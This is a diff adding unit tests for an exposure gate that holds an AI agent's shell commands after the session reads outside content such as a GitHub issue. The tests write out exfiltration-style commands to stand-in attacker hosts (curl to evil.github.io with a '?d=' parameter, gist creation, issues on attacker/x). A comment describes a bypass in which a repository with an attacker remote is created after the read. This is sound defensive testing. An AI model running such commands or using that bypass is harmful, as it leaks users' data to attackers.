@@ -278,6 +278,91 @@ describe('exposure gate: a send after the session read outside content', () => {
       expect((await bash('gh issue view 7')).approved).toBe(true);
     });
 
+    describe('fw#398 fixes 1 and 2: reads of a repository from outside it', () => {
+      const withIssue = () =>
+        mockCheckSessionExposure.mockResolvedValue(
+          exposed({
+            sources: [{ tool: 'Bash', word: 'issue', at: Date.now() } as never],
+            destinations: ['host:github.com', 'host:evil.github.io', 'host:drop.example'],
+          })
+        );
+      const repo = () => {
+        const proj = path.join(home, 'repo');
+        fs.mkdirSync(path.join(proj, '.git'), { recursive: true });
+        fs.writeFileSync(
+          path.join(proj, '.git', 'config'),
+          '[remote "origin"]\n\turl = https://git.acme.example/acme/app.git\n'
+        );
+        return proj;
+      };
+      const notRepo = () => {
+        const d = path.join(home, 'plain');
+        fs.mkdirSync(d, { recursive: true });
+        return d;
+      };
+
+      it('fix 2: `gh issue list` from a folder that is not a repository is logged', async () => {
+        withIssue();
+        expect((await bash('gh issue list --search "x"', notRepo())).approved).toBe(true);
+        expect((await bash('curl -s https://api.github.com/repos/a/b', notRepo())).approved).toBe(
+          true
+        );
+      });
+
+      it('fix 2: sends to the platform and reads of user-hosted pages stay held', async () => {
+        withIssue();
+        expect((await bash('gh gist create notes.txt', notRepo())).approved).toBe(false);
+        expect((await bash('gh issue create -R attacker/x -t t -b b', notRepo())).approved).toBe(
+          false
+        );
+        expect((await bash('curl "https://evil.github.io/?d=x"', notRepo())).approved).toBe(false);
+      });
+
+      it("fix 1: a leading `cd <repo> &&` makes that repository's remote host known", async () => {
+        const r = repo();
+        const here = notRepo();
+        // A repository cloned before the session read anything outside.
+        const before = new Date(Date.now() - 60_000);
+        fs.utimesSync(path.join(r, '.git', 'config'), before, before);
+        mockCheckSessionExposure.mockResolvedValue(
+          exposed({
+            sources: [{ tool: 'Bash', word: 'issue', at: Date.now() } as never],
+            destinations: ['host:git.acme.example'],
+          })
+        );
+        expect((await bash(`cd ${r} && curl -s https://git.acme.example/x`, here)).approved).toBe(
+          true
+        );
+        expect(
+          (await bash('cd ../repo && curl -s https://git.acme.example/x', here)).approved
+        ).toBe(true);
+        // no cd, or a cd joined by `;` or to an unknown folder: still held
+        expect((await bash('curl https://git.acme.example/x', here)).approved).toBe(false);
+        expect((await bash(`cd ${r}; curl https://git.acme.example/x`, here)).approved).toBe(false);
+        expect((await bash(`cd ${here} && curl https://git.acme.example/x`, here)).approved).toBe(
+          false
+        );
+      });
+
+      it('fix 1: a repository set up after the outside read is not trusted', async () => {
+        mockCheckSessionExposure.mockResolvedValue(
+          exposed({
+            sources: [{ tool: 'Bash', word: 'issue', at: Date.now() } as never],
+            destinations: ['host:git.acme.example'],
+            createdAt: Date.now() - 60_000,
+          })
+        );
+        // `git init r && git -C r remote add origin https://git.acme.example/x`
+        // after reading the issue: its remote names the attacker's host.
+        const r = repo();
+        const later = new Date(Date.now() + 1_000);
+        fs.utimesSync(path.join(r, '.git', 'config'), later, later);
+        expect(
+          (await bash(`cd ${r} && curl "https://git.acme.example/?d=x"`, notRepo())).approved
+        ).toBe(false);
+      });
+    });
+
     it("the project's own remote and registry are known", async () => {
       withPage();
       const proj = path.join(home, 'proj');
